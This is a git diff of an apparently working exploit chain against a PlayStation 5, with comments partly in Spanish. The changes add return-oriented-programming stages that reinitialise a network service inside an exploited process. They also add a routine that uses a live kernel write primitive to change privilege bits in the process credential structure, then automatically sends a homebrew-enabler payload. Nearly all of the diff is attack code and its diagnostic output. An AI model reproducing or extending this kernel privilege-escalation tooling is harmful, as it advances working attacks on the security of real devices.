@@ -218,15 +218,13 @@ def build_gpu_init_rop(N, LC, LK, BUF, conn_fd_loc):
     # DHCPv6/session block, BSS unlink artifacts, restore data_start.  Without
     # this the console dies several seconds after the exploit.
     align_even()
-    r.pop_rdi(N + _r.N_SESSION_HEAD)
+    r.pop_rdi(N + _r.N_OFF_TMR6)
     r.pop_rsi(0)
-    r.pop_rdx(0x58)
+    r.pop_rdx(0x20)
     r.qw(LC + _r._lc['memset_entry'])
-    r.pop_rax(0)
-    r.pop_rdi(N + 0x50008); r.store()
-    r.pop_rdi(N + 0x50010); r.store()
     r.pop_rax(N + _r.N_BUF_RECV)
     r.pop_rdi(N + _r.N_DATA_START); r.store()
+    r.repair_sync_compact(align_even)
 
     # R11aj: TCP_NODELAY en el socket TCP aceptado (fd guardado en
     # [conn_fd_loc]) para eliminar los stalls Nagle+delayed-ACK (~50-60 ms
@@ -532,6 +530,167 @@ def build_gpu_halt_stage(N, LC, LK, stage_addr):
     out = wrap(r.build(), stage_addr)
     assert len(out) <= REPORT_OFF, f'halt stage too large: {len(out):#x}'
     return out
+
+
+def build_gpu_restart_eventloop_stage(N, LC, LK, stage_addr, conn_fd_loc=None):
+    """R11ck-14: clean SceNetAddrconfig6 breaker re-init after closing old fds.
+
+    R11ck-13 called 0x20560 full init without closing the boot fds that the
+    narrow repair preserved.  0x20560 opens a new UDP socket and binds it to
+    [::]:0x222 (DHCPv6 port 546: 0x42e0->0x7630->plt_bind 0x314f0), while the
+    old boot socket at 0x65248 is still open and bound to 546 -> bind fails
+    with EADDRINUSE and 0x20560 takes its error path (0x2097a..0x209c6):
+    frees 0x65260, closes the new fds, zeroes 0x65218..0x6526f and returns.
+    That left 0x65270/80/84 intact, session N+0x4a4f0 not freed, sync flag=1
+    (all observed in posttest-146 dump).  Fix: close the 3 old boot fds
+    (0x65248/4c/50, values loaded at runtime before 0x20560 overwrites the
+    slots), then signal sync idx3, clear flag 0x65268, and call
+    0x20560(edi=-1, rsi=rdx=0, ecx=0x1000, r8d=0x2bc).  On success it opens
+    new fds, allocates 0x65260, creates a fresh 0x214d0 thread, sets bit0 and
+    returns via 0x20bdd; session list 0x65218/0x65220 and session 0x4a4f0 are
+    preserved (same as clean boot).  Finally send 0x28 bytes from 0x65248 as
+    an ack (fds/tid/buf/flags) and halt the old ROP thread.
+    """
+    r = Rop(N, LC, LK, stage_addr + 0x50, conn_fd_loc=conn_fd_loc)
+
+    def align_even():
+        if (r.pos() // 8) % 2 == 1:
+            r.nop()
+
+    # R11ck-15: instrumented ack buffer placed after halt() (0x80 bytes).
+    pending = []
+    def save_rax(field):
+        r.pop_rdi(0)                    # patched -> &ack[field]
+        slot = r.pos() - 8
+        r.store()                       # *(&ack[field]) = rax
+        pending.append((slot, field))
+
+    def read_save(addr, field):
+        r.pop_rdi(addr)
+        r.qw(LC + _r.LC_LOAD_RDI)       # rax = qword [addr]
+        save_rax(field)
+
+    # R11ck-15: close old boot fds BEFORE 0x20560 reopens/binds them.
+    # Mirror the library's own cleanup (0x20560 error path / 0x20c30):
+    # sockets 0x65248/4c via 0x44A0 (sceNetSocketClose), epoll fd 0x65250
+    # via 0x44E0 (raw close).  Ack: pre values, close returns, 0x20560 ret
+    # and post state.  Re-load [slot] after read_save (store may clobber rax).
+    def close_slot(slot, close_fn, pre_field, ret_field):
+        read_save(N + slot, pre_field)
+        r.pop_rdi(N + slot)
+        r.qw(LC + _r.LC_LOAD_RDI)       # rax = qword [slot] (low dword = fd)
+        r.pop_rdi(0)                    # patched -> &fd_operand
+        fd_store_operand = r.pos() - 8
+        r.store()                       # *(&fd_operand) = rax
+        r.align()
+        fd_operand = r.pos() + 8
+        r.pop_rdi(0)                    # patched with runtime fd
+        r.qw(close_fn)                  # close wrapper (edi=low32)
+        r.set(fd_store_operand, r.addr(fd_operand))
+        save_rax(ret_field)             # close return value (eax)
+
+    close_slot(0x65248, N + 0x44A0, 0x00, 0x18)
+    close_slot(0x6524C, N + 0x44A0, 0x08, 0x20)
+    close_slot(0x65250, N + 0x44E0, 0x10, 0x28)
+
+    # Ensure 0x20560's initial sync wait returns (signal idx3).
+    align_even()
+    r.pop_rdi(N + 0x64128)
+    r.pop_rsi(1)
+    r.qw(N + 0x1DD0)
+
+    # Clear 0x65268 bit0 (and stale flag bits) so 0x20560 performs full init.
+    r.pop_rax(0)
+    r.pop_rdi(N + 0x65268)
+    r.store()
+
+    align_even()
+    r.set_r8(0x2BC)                 # r8d saved to 0x65280 (original value)
+    r.pop_rdi(0xFFFFFFFF)           # edi=-1: init resources, skip session add
+    r.pop_rsi(0)
+    r.pop_rdx(0)
+    r.pop_rcx(0x1000)               # ecx saved to 0x65284 (original value)
+    r.qw(N + 0x20560)               # full Addrconfig6 resource/thread init
+    save_rax(0x30)                  # 0x20560 return code
+
+    # Post state (R11ck-15): fds, tid, buffer, flags, sync, session list, start.
+    for addr, field in ((0x65248, 0x38), (0x65250, 0x40), (0x65258, 0x48),
+                        (0x65260, 0x50), (0x65268, 0x58), (0x64138, 0x60),
+                        (0x65218, 0x68), (0x65220, 0x70), (0x65270, 0x78)):
+        read_save(N + addr, field)
+
+    # R11ck-15 probes: call the first 3 init primitives directly and record
+    # returns, to separate steps 1-3 failures (0x20560 returns 0x80411506
+    # without setting r13d for them) from later bind/setsockopt/thread errors.
+    # Leaked probe fds are harmless (unbound, no port 546; stage then halts).
+    r.align()
+    r.pop_rdi(N + 0x3D002)          # "SceNetAddrConfig6"
+    r.pop_rsi(0x1C)                 # AF_INET6
+    r.pop_rdx(2)                    # SOCK_DGRAM
+    r.pop_rcx(0)
+    r.qw(N + 0x4220)                # probe socket DGRAM
+    save_rax(0x80)
+    r.align()
+    r.pop_rdi(N + 0x3B3D7)          # "SceNetAddrConfig6Icmp"
+    r.pop_rsi(0x1C)                 # AF_INET6
+    r.pop_rdx(3)                    # SOCK_RAW
+    r.pop_rcx(0x3A)                 # IPPROTO_ICMPV6
+    r.qw(N + 0x4220)                # probe socket RAW/ICMPv6
+    save_rax(0x88)
+    r.align()
+    r.pop_rdi(N + 0x3D002)          # "SceNetAddrConfig6"
+    r.pop_rsi(0)                    # flags=0 (sceNetEpollCreate-like)
+    r.qw(N + 0x44B0)                # probe epoll create
+    save_rax(0x90)
+
+    if r.conn_fd_loc is not None:
+        ack_send = r.tcp_send(0xA0)     # patched to &ack after data placement
+    else:
+        ack_send = None
+    r.halt()
+    rep_off = r.zeros(0xA0)
+    for slot, field in pending:
+        r.set(slot, r.addr(rep_off + field))
+    if ack_send is not None:
+        r.set(ack_send, r.addr(rep_off))
+    out = wrap(r.build(), stage_addr)
+    assert len(out) <= REPORT_OFF, f'restart stage too large: {len(out):#x}'
+    return out
+
+def _send_eventloop_restart(conn, p, N, LC, LK, label='grow full'):
+    """Send the R11ck-15 event-loop re-init stage and log its 0x80B ack."""
+    try:
+        which = p.cur_stage
+        sa = p.stage_addr(which)
+        st = build_gpu_restart_eventloop_stage(N, LC, LK, sa, p.conn_fd_loc)
+        conn.sendall(st.ljust(STAGE_SIZE, b'\x00'))
+        print(f'    {label}: event-loop restart stage sent')
+        rep = p.recv_n(0xA0, 4)
+        if len(rep) == 0xA0:
+            q = struct.unpack('<20Q', rep)
+            pre0, pre1, pre2, c0, c1, c2, r20560 = q[:7]
+            post = q[7:]
+            fd0 = post[0] & 0xFFFFFFFF
+            fd1 = post[0] >> 32
+            fd2 = post[1] & 0xFFFFFFFF
+            tid, buf, flags, sync = post[2], post[3], post[4] & 0xFFFFFFFF, post[5]
+            head, tail, start = post[6], post[7], post[8]
+            pd, pr, pe = q[16], q[17], q[18]
+            ok = (fd0 > 0 and fd1 > 0 and fd2 > 0 and tid != 0 and
+                  buf != 0 and (flags & 1))
+            print(f'    {label}: event-loop restart ack pre=({pre0:#x},{pre1:#x},'
+                  f'{pre2:#x}) close=({c0:#x},{c1:#x},{c2:#x}) '
+                  f'ret={r20560:#x} fd=({fd0},{fd1},{fd2}) tid=0x{tid:x} '
+                  f'buf=0x{buf:x} flags={flags:#x} sync={sync} '
+                  f'head=0x{head:x} tail=0x{tail:x} start=0x{start:x} '
+                  f'probe=(dgram:{pd:#x} raw:{pr:#x} epoll:{pe:#x}) '
+                  f'{"OK" if ok else "FAIL"}')
+        else:
+            print(f'    {label}: event-loop restart ack missing ({len(rep)}B)')
+        return True
+    except Exception as e:
+        print(f'    {label}: event-loop restart failed: {e}')
+        return False
 
 
 def make_pat():
@@ -3616,6 +3775,67 @@ class GpuPort:
                                  all(s64(x) == 0 for x in v))
         return True
 
+    def unlock_socketex_cred(self):
+        """R11ck-17: clear cred+0x6f bit 0x20 while fchown primitive is live.
+
+        Kernel 13.60/14.22/14.x socketex (sys113) checks helper 0x80811c30:
+            ((cred+0x6f & 0x20) && (cred+0x82 & 0x80)) -> ENOSYS (0x4e)
+        13.60 helper 0xffffffff9e9f9540 and 14.22 0xffffffff80811c30 are
+        byte-identical.  jit_write set cred+0x6f |= 0x60 and cred+0x82 |= 0x80
+        (hi 0x90000000 -> 0xf0000000, a82 0x40008000 -> 0x40008080), which
+        enabled that gate; 0x20560's first socketex then failed ENOSYS.
+        R11ck-16 cleared it after verify, but _restore_all_targets at the end
+        of verify already removed the injected fde rows, so fchown(hitFd+slot)
+        touched a normal fd and the cred write was a silent no-op (rets 0).
+        Fix: run right after jit call entry returns, BEFORE verify/restore,
+        using the still-live fchown primitive.  Clear ONLY cred+0x6f bit 0x20
+        (hi = jitC1Hi | 0x40000000 -> byte +0x6f = 0xd0); keep bit 0x40 and
+        cred+0x82=0x80 so jitshm (c50 / 0x80811cb0) still works for HEN.
+        Readback slots 7/8/19 prove the actual cred values after the write.
+        """
+        q = self.q
+        lc = q.get('liveCred') or 0
+        if not lc or q.get('jitC1Lo') is None or q.get('jitC1Hi') is None:
+            print('    cred(socketex unlock): missing liveCred/c1 state')
+            return False
+        if q.get('credUnlocked'):
+            print('    cred(socketex unlock): already unlocked')
+            return True
+        lo = q.get('jitC1Lo', 0) & 0xFFFFFFFF
+        new_hi = (q.get('jitC1Hi', 0) | 0x40000000) & 0xFFFFFFFF
+        cur_hi = (q.get('jitC1Hi', 0) | 0x60000000) & 0xFFFFFFFF
+        self.set_slot(20, (lc + 0x68 - 0x14) & M64)
+        for idx, off in ((7, 0x68), (8, 0x6C), (19, 0x82)):
+            self.set_slot(idx, (lc + off - 0xBC) & M64)
+        a = self.arena
+        def body(r, rep, ro):
+            self.sc(r, 123, q['hitFd'] + 20, lo, new_hi, out=rep + ro)
+            self.sc(r, 54, q['hitFd'] + 7, 0x4004A101,
+                    a + F_OUT + 0x00, out=rep + ro + 8)
+            self.sc(r, 54, q['hitFd'] + 8, 0x4004A101,
+                    a + F_OUT + 0x10, out=rep + ro + 0x10)
+            self.sc(r, 54, q['hitFd'] + 19, 0x4004A101,
+                    a + F_OUT + 0x20, out=rep + ro + 0x18)
+        rep, blobs = self.page_stage(q['pm4W24'], body, 0x40,
+                                     extra_writes=[(a + F_OUT, 0x30)],
+                                     post_reads=[0x30])
+        if len(rep) != 0x40 or len(blobs[0]) != 0x30:
+            print(f'    cred(socketex unlock): readback missing '
+                  f'({len(rep)}/{len(blobs[0])})')
+            return False
+        rets = struct.unpack_from('<4Q', rep, 0x20)
+        b = blobs[0]
+        lb = u32(b, 0); hb = u32(b, 0x10); a82b = u32(b, 0x20)
+        ok = (all(s64(x) == 0 for x in rets)
+              and ((hb >> 24) & 0x20) == 0 and (a82b & 0x80) != 0)
+        print(f'    cred(socketex unlock): hi 0x{cur_hi:08x} -> 0x{hb:08x} '
+              f'a82=0x{a82b:08x} rets={list(map(hex, rets))} ok={ok}')
+        if ok:
+            q['jitC1HiBack'] = hb
+            q['jitA82Back'] = a82b
+            q['credUnlocked'] = True
+        return ok
+
     def _cleanup_fds(self, q):
         start = q['firstDup']; end = q['lastDup']
         expected = q.get('expectedDups', end - start + 1)
@@ -4870,6 +5090,14 @@ class GpuPort:
                           f'payloadout=0x{outu:x} ({outs}) entryOk={ok}')
                     if self._jit_retry_after_fail(ok, outs):
                         continue
+                    if ok:
+                        # R11ck-17: clear socketex-blocking cred bit now,
+                        # while the kprep fchown write primitive is still
+                        # live (verify's _restore_all_targets removes it).
+                        try:
+                            self.unlock_socketex_cred()
+                        except Exception as e:
+                            print(f'    cred(socketex unlock) failed: {e}')
                     q['jitDone'] = True; q['jxStep'] = 'done'; q['phase'] = 'verify'
                     continue
                 to_verify(); continue
@@ -5780,6 +6008,7 @@ def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
     # R11cf: sin espera pre-call; payload call inmediato y early-LNC retry
     # dentro de auto_send_hen.  Aqui NO se re-invoca main (moto-93b).
     # R11bl: only auto-HEN after post phases completed; skip on aborted/dead console.
+    hen_ok = False
     if post_ok and p.q.get('verifyOk') and p.q.get('jxOk'):
         # R11cj: red de seguridad post-payload-call: si full<4 -> NO enviar
         # HEN (heartbeats 0.25s max 4s); si canal muerto/timeout -> C' sin
@@ -5795,24 +6024,30 @@ def run_growth_full(conn, N, LC, LK, BUF_ADDR, recv_n, ps5_ip=None):
                 send_hen = False
         if send_hen:
             try:
-                auto_send_hen(
+                hen_ok = bool(auto_send_hen(
                     ps5_ip,
                     proc_names=(p.q.get('bootProbeNames')
                                 or p.q.get('payloadNames')),
                     proc_count=(p.q.get('bootProbeProcs')
                                 if p.q.get('bootProbeNames')
-                                else p.q.get('payloadProcCount')))
+                                else p.q.get('payloadProcCount'))))
             except Exception as e:
                 print(f'    grow full: auto_send_hen failed: {e}')
-    try:
-        which = p.cur_stage
-        sa = p.stage_addr(which)
-        halt = build_gpu_halt_stage(N, LC, LK, sa)
-        conn.sendall(halt.ljust(STAGE_SIZE, b'\x00'))
-        print('    grow full: ROP thread parked')
-    except Exception as e:
-        v = classify_send_exception(e)
-        if v:
-            LAST_TRANSPORT_VERDICT = v
-            print(f'    grow full: transport verdict: {v}')
-        print(f'    grow full: halt send failed: {e}')
+    restart_ok = False
+    if hen_ok:
+        # R11ck-17: socketex cred bit cleared earlier (jit_exec, before the
+        # verify restore disabled the fchown write primitive); restart now.
+        restart_ok = _send_eventloop_restart(conn, p, N, LC, LK, 'grow full')
+    if not restart_ok:
+        try:
+            which = p.cur_stage
+            sa = p.stage_addr(which)
+            halt = build_gpu_halt_stage(N, LC, LK, sa)
+            conn.sendall(halt.ljust(STAGE_SIZE, b'\x00'))
+            print('    grow full: ROP thread parked')
+        except Exception as e:
+            v = classify_send_exception(e)
+            if v:
+                LAST_TRANSPORT_VERDICT = v
+                print(f'    grow full: transport verdict: {v}')
+            print(f'    grow full: halt send failed: {e}')
